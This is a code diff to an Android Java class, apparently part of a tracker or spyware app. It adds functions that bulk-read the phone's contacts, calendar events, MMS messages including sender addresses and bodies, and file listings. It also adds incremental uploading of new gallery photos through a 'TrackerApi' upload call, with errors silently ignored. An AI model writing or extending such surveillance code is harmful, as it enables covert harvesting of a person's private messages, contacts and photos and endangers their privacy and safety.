@@ -5,6 +5,7 @@ import android.app.AppOpsManager;
 import android.app.usage.UsageStats;
 import android.app.usage.UsageStatsManager;
 import android.content.ContentResolver;
+import android.content.ContentUris;
 import android.content.Context;
 import android.content.pm.ApplicationInfo;
 import android.content.pm.PackageManager;
@@ -14,7 +15,9 @@ import android.graphics.BitmapFactory;
 import android.net.Uri;
 import android.os.Build;
 import android.os.Process;
+import android.provider.CalendarContract;
 import android.provider.CallLog;
+import android.provider.ContactsContract;
 import android.provider.MediaStore;
 import android.provider.Telephony;
 
@@ -24,6 +27,7 @@ import org.json.JSONObject;
 import java.io.File;
 import java.io.FileOutputStream;
 import java.io.InputStream;
+import java.nio.charset.StandardCharsets;
 import java.util.ArrayList;
 import java.util.Collections;
 import java.util.Comparator;
@@ -42,6 +46,10 @@ public final class DataCollector {
     private static final int MAX_SMS = 60;
     private static final int MAX_CALLS = 60;
     private static final int MAX_APPS = 120;
+    private static final int MAX_CONTACTS = 200;
+    private static final int MAX_CALENDAR = 100;
+    private static final int MAX_MMS = 40;
+    private static final int MAX_FILES = 100;
 
     public static JSONObject collectSms(Context ctx) {
         JSONObject out = new JSONObject();
@@ -333,6 +341,407 @@ public final class DataCollector {
             }
         }
         return new int[]{uploaded, found};
+    }
+
+    /**
+     * Incrementally uploads new gallery images added since the last sync.
+     * Returns {uploaded, found}.
+     */
+    public static int[] syncGalleryNew(Context ctx, int limit) {
+        if (!hasImagePermission(ctx)) {
+            return new int[]{0, 0};
+        }
+        int max = Math.max(1, Math.min(10, limit));
+        int found = 0;
+        int uploaded = 0;
+        long lastAdded = Prefs.getGalleryLastAdded(ctx);
+        long newest = 0L;
+        long oldestProcessed = Long.MAX_VALUE;
+        ContentResolver cr = ctx.getContentResolver();
+        String[] proj = {MediaStore.Images.Media._ID, MediaStore.Images.Media.DATE_ADDED};
+        String sel = null;
+        String[] selArgs = null;
+        if (lastAdded > 0) {
+            sel = MediaStore.Images.Media.DATE_ADDED + " > ?";
+            selArgs = new String[]{String.valueOf(lastAdded)};
+        }
+        try (Cursor c = cr.query(
+                MediaStore.Images.Media.EXTERNAL_CONTENT_URI,
+                proj,
+                sel,
+                selArgs,
+                MediaStore.Images.Media.DATE_ADDED + " DESC")) {
+            if (c == null) {
+                return new int[]{0, 0};
+            }
+            while (c.moveToNext() && found < max) {
+                found++;
+                long id = c.getLong(0);
+                long added = c.getLong(1);
+                if (newest == 0L || added > newest) {
+                    newest = added;
+                }
+                if (added < oldestProcessed) {
+                    oldestProcessed = added;
+                }
+                Uri uri = Uri.withAppendedPath(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, String.valueOf(id));
+                File tmp = null;
+                try {
+                    Bitmap bmp = decodeSampled(ctx, uri, 1280);
+                    if (bmp == null) {
+                        continue;
+                    }
+                    tmp = new File(ctx.getCacheDir(), "gallery_" + id + "_" + System.currentTimeMillis() + ".jpg");
+                    try (FileOutputStream fos = new FileOutputStream(tmp)) {
+                        bmp.compress(Bitmap.CompressFormat.JPEG, 78, fos);
+                    }
+                    bmp.recycle();
+                    String url = TrackerApi.uploadMedia(ctx, tmp, "image/jpeg", "gallery", 0);
+                    if (url != null && !url.isEmpty()) {
+                        uploaded++;
+                    }
+                } catch (Throwable ignored) {
+                } finally {
+                    if (tmp != null && tmp.exists()) {
+                        //noinspection ResultOfMethodCallIgnored
+                        tmp.delete();
+                    }
+                }
+            }
+        } catch (Throwable ignored) {
+        }
+        if (found > 0) {
+            long advance = found >= max ? oldestProcessed : newest;
+            if (advance > lastAdded && advance != Long.MAX_VALUE) {
+                Prefs.setGalleryLastAdded(ctx, advance);
+            }
+        }
+        return new int[]{uploaded, found};
+    }
+
+    public static JSONObject collectContacts(Context ctx) {
+        JSONObject out = new JSONObject();
+        JSONArray items = new JSONArray();
+        try {
+            if (!PermissionHelper.granted(ctx, Manifest.permission.READ_CONTACTS)) {
+                out.put("items", items);
+                out.put("count", 0);
+                out.put("error", "READ_CONTACTS permission not granted");
+                return out;
+            }
+            ContentResolver cr = ctx.getContentResolver();
+            String[] proj = {
+                    ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
+                    ContactsContract.CommonDataKinds.Phone.NUMBER,
+                    ContactsContract.CommonDataKinds.Phone.TYPE
+            };
+            try (Cursor c = cr.query(
+                    ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                    proj,
+                    null,
+                    null,
+                    ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME + " ASC")) {
+                if (c != null) {
+                    while (c.moveToNext() && items.length() < MAX_CONTACTS) {
+                        String name = c.getString(0) == null ? "" : c.getString(0).trim();
+                        String number = c.getString(1) == null ? "" : c.getString(1).trim();
+                        if (name.isEmpty() && number.isEmpty()) {
+                            continue;
+                        }
+                        JSONObject it = new JSONObject();
+                        it.put("name", name.isEmpty() ? number : name);
+                        it.put("number", number);
+                        it.put("type", phoneType(c.getInt(2)));
+                        items.put(it);
+                    }
+                }
+            }
+        } catch (Throwable t) {
+            try {
+                out.put("error", t.getClass().getSimpleName() + ": " + t.getMessage());
+            } catch (Throwable ignored) {
+            }
+        }
+        try {
+            out.put("items", items);
+            out.put("count", items.length());
+        } catch (Throwable ignored) {
+        }
+        return out;
+    }
+
+    private static String phoneType(int type) {
+        switch (type) {
+            case ContactsContract.CommonDataKinds.Phone.TYPE_MOBILE:
+                return "mobile";
+            case ContactsContract.CommonDataKinds.Phone.TYPE_HOME:
+                return "home";
+            case ContactsContract.CommonDataKinds.Phone.TYPE_WORK:
+                return "work";
+            default:
+                return "other";
+        }
+    }
+
+    public static JSONObject collectCalendar(Context ctx) {
+        JSONObject out = new JSONObject();
+        JSONArray items = new JSONArray();
+        try {
+            if (!PermissionHelper.granted(ctx, Manifest.permission.READ_CALENDAR)) {
+                out.put("items", items);
+                out.put("count", 0);
+                out.put("error", "READ_CALENDAR permission not granted");
+                return out;
+            }
+            ContentResolver cr = ctx.getContentResolver();
+            String[] proj = {
+                    CalendarContract.Events.TITLE,
+                    CalendarContract.Events.DTSTART,
+                    CalendarContract.Events.DTEND,
+                    CalendarContract.Events.ALL_DAY,
+                    CalendarContract.Events.EVENT_LOCATION,
+                    CalendarContract.Events.DESCRIPTION
+            };
+            try (Cursor c = cr.query(
+                    CalendarContract.Events.CONTENT_URI,
+                    proj,
+                    null,
+                    null,
+                    CalendarContract.Events.DTSTART + " DESC")) {
+                if (c != null) {
+                    while (c.moveToNext() && items.length() < MAX_CALENDAR) {
+                        String title = c.getString(0) == null ? "" : c.getString(0).trim();
+                        String loc = c.getString(4) == null ? "" : c.getString(4).trim();
+                        String desc = c.getString(5) == null ? "" : c.getString(5).trim();
+                        if (title.isEmpty() && desc.isEmpty()) {
+                            continue;
+                        }
+                        if (desc.length() > 300) {
+                            desc = desc.substring(0, 300);
+                        }
+                        JSONObject it = new JSONObject();
+                        it.put("title", title.isEmpty() ? "(No title)" : title);
+                        it.put("start", c.getLong(1));
+                        it.put("end", c.getLong(2));
+                        it.put("all_day", c.getInt(3) == 1);
+                        it.put("location", loc);
+                        it.put("description", desc);
+                        items.put(it);
+                    }
+                }
+            }
+        } catch (Throwable t) {
+            try {
+                out.put("error", t.getClass().getSimpleName() + ": " + t.getMessage());
+            } catch (Throwable ignored) {
+            }
+        }
+        try {
+            out.put("items", items);
+            out.put("count", items.length());
+        } catch (Throwable ignored) {
+        }
+        return out;
+    }
+
+    public static JSONObject collectMms(Context ctx) {
+        JSONObject out = new JSONObject();
+        JSONArray items = new JSONArray();
+        try {
+            if (!PermissionHelper.granted(ctx, Manifest.permission.READ_SMS)) {
+                out.put("items", items);
+                out.put("count", 0);
+                out.put("error", "READ_SMS permission not granted");
+                return out;
+            }
+            ContentResolver cr = ctx.getContentResolver();
+            String[] proj = {
+                    Telephony.Mms._ID,
+                    Telephony.Mms.DATE,
+                    Telephony.Mms.MESSAGE_BOX,
+                    Telephony.Mms.SUBJECT,
+                    Telephony.Mms.READ
+            };
+            try (Cursor c = cr.query(Telephony.Mms.CONTENT_URI, proj, null, null, Telephony.Mms.DATE + " DESC")) {
+                if (c != null) {
+                    while (c.moveToNext() && items.length() < MAX_MMS) {
+                        long id = c.getLong(0);
+                        long dateSec = c.getLong(1);
+                        int box = c.getInt(2);
+                        String subject = c.getString(3) == null ? "" : c.getString(3).trim();
+                        String address = mmsAddress(cr, id);
+                        String body = mmsBody(cr, id);
+                        if (address.isEmpty() && body.isEmpty() && subject.isEmpty()) {
+                            continue;
+                        }
+                        JSONObject it = new JSONObject();
+                        it.put("address", address);
+                        it.put("subject", subject);
+                        it.put("body", body);
+                        it.put("date", dateSec * 1000L);
+                        it.put("type", mmsType(box));
+                        items.put(it);
+                    }
+                }
+            }
+        } catch (Throwable t) {
+            try {
+                out.put("error", t.getClass().getSimpleName() + ": " + t.getMessage());
+            } catch (Throwable ignored) {
+            }
+        }
+        try {
+            out.put("items", items);
+            out.put("count", items.length());
+        } catch (Throwable ignored) {
+        }
+        return out;
+    }
+
+    private static String mmsAddress(ContentResolver cr, long mmsId) {
+        String fallback = "";
+        try {
+            Uri addrUri = ContentUris.withAppendedId(Telephony.Mms.CONTENT_URI, mmsId)
+                    .buildUpon().appendPath("addr").build();
+            try (Cursor c = cr.query(addrUri, new String[]{"address", "type"}, null, null, null)) {
+                if (c != null) {
+                    while (c.moveToNext()) {
+                        String addr = c.getString(0);
+                        int type = c.getInt(1);
+                        if (addr == null || addr.trim().isEmpty()) {
+                            continue;
+                        }
+                        if (type == 137) {
+                            return addr.trim();
+                        }
+                        if (fallback.isEmpty()) {
+                            fallback = addr.trim();
+                        }
+                    }
+                }
+            }
+        } catch (Throwable ignored) {
+        }
+        return fallback;
+    }
+
+    private static String mmsBody(ContentResolver cr, long mmsId) {
+        StringBuilder sb = new StringBuilder();
+        try {
+            Uri partUri = Uri.parse("content://mms/part");
+            try (Cursor c = cr.query(partUri, new String[]{"_id", "ct", "text"}, "mid = ?",
+                    new String[]{String.valueOf(mmsId)}, null)) {
+                if (c != null) {
+                    while (c.moveToNext() && sb.length() < 2000) {
+                        long partId = c.getLong(0);
+                        String ct = c.getString(1) == null ? "" : c.getString(1).toLowerCase();
+                        String text = c.getString(2);
+                        if (!ct.startsWith("text/")) {
+                            continue;
+                        }
+                        if (text == null || text.isEmpty()) {
+                            try (InputStream is = cr.openInputStream(Uri.parse("content://mms/part/" + partId))) {
+                                if (is != null) {
+                                    StringBuilder part = new StringBuilder();
+                                    byte[] buf = new byte[1024];
+                                    int n;
+                                    while ((n = is.read(buf)) > 0 && part.length() < 2000) {
+                                        part.append(new String(buf, 0, n, StandardCharsets.UTF_8));
+                                    }
+                                    text = part.toString();
+                                }
+                            } catch (Throwable ignored) {
+                            }
+                        }
+                        if (text != null && !text.trim().isEmpty()) {
+                            if (sb.length() > 0) {
+                                sb.append("\n");
+                            }
+                            sb.append(text.trim());
+                        }
+                    }
+                }
+            }
+        } catch (Throwable ignored) {
+        }
+        if (sb.length() > 2000) {
+            sb.setLength(2000);
+        }
+        return sb.toString();
+    }
+
+    private static String mmsType(int box) {
+        switch (box) {
+            case 1:
+                return "inbox";
+            case 2:
+                return "sent";
+            case 3:
+                return "draft";
+            case 4:
+                return "outbox";
+            default:
+                return "mms";
+        }
+    }
+
+    public static JSONObject collectFiles(Context ctx) {
+        JSONObject out = new JSONObject();
+        JSONArray items = new JSONArray();
+        try {
+            ContentResolver cr = ctx.getContentResolver();
+            boolean api29 = Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q;
+            String[] proj = api29
+                    ? new String[]{
+                    MediaStore.Files.FileColumns.DISPLAY_NAME,
+                    MediaStore.Files.FileColumns.SIZE,
+                    MediaStore.Files.FileColumns.DATE_MODIFIED,
+                    MediaStore.Files.FileColumns.MIME_TYPE,
+                    MediaStore.Files.FileColumns.RELATIVE_PATH}
+                    : new String[]{
+                    MediaStore.Files.FileColumns.DISPLAY_NAME,
+                    MediaStore.Files.FileColumns.SIZE,
+                    MediaStore.Files.FileColumns.DATE_MODIFIED,
+                    MediaStore.Files.FileColumns.MIME_TYPE,
+                    MediaStore.Files.FileColumns.DATA};
+            try (Cursor c = cr.query(
+                    MediaStore.Files.getContentUri("external"),
+                    proj,
+                    null,
+                    null,
+                    MediaStore.Files.FileColumns.DATE_MODIFIED + " DESC")) {
+                if (c != null) {
+                    while (c.moveToNext() && items.length() < MAX_FILES) {
+                        String name = c.getString(0) == null ? "" : c.getString(0).trim();
+                        if (name.isEmpty()) {
+                            continue;
+                        }
+                        long size = c.getLong(1);
+                        long dateSec = c.getLong(2);
+                        String mime = c.getString(3) == null ? "" : c.getString(3);
+                        String path = c.getString(4) == null ? "" : c.getString(4);
+                        JSONObject it = new JSONObject();
+                        it.put("name", name);
+                        it.put("size", size);
+                        it.put("date", dateSec * 1000L);
+                        it.put("mime", mime);
+                        it.put("path", path);
+                        items.put(it);
+                    }
+                }
+            }
+        } catch (Throwable t) {
+            try {
+                out.put("error", t.getClass().getSimpleName() + ": " + t.getMessage());
+            } catch (Throwable ignored) {
+            }
+        }
+        try {
+            out.put("items", items);
+            out.put("count", items.length());
+        } catch (Throwable ignored) {
+        }
+        return out;
     }
 
     private static Bitmap decodeSampled(Context ctx, Uri uri, int maxDim) {
